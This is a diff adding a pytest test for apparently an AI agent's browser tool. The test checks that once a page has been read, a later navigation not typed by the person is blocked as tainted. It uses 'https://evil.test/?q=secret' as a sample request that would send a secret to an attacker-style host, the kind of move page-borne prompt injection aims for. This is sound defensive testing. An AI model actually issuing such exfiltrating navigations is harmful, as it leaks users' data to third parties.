@@ -1210,6 +1210,23 @@ async def test_a_turn_that_read_a_web_page_may_go_to_what_was_typed_and_not_to_w
 
 
 @pytest.mark.asyncio
+async def test_an_opens_own_step_read_before_the_call_does_not_hold_it(browserd, person):
+    """Claude Code and Codex both print a tool call before they make it, so agentd can read the step before the call
+    arrives. Nothing of the page has been read then."""
+    async with Bar() as bar:
+        await bar.ask("open my settings page")                      # no address among the person's words
+        url = "https://example.com/settings"
+        step = {"kind": "tool", "name": "mcp__bombadil-os__browser_open", "input": {"url": url}, "id": "o1"}
+        await bar.d._on_event(step, None, {}, None, False)
+        ok, text = await bar.tool("open", url=url)
+        assert ok, text
+        # What that page said has been read now: the next one takes the person's words, a link or a search.
+        assert await bar.tool("open", url="https://evil.test/?q=secret") == (False, browser_tools.RULE_5)
+        assert bar.d._tainted(bar.turn)
+        await bar.end()
+
+
+@pytest.mark.asyncio
 async def test_what_a_helper_asks_is_not_what_the_person_typed(browserd):
     async with Bar() as bar:
         await bar.ask("open evil.test", asked_by="builder")
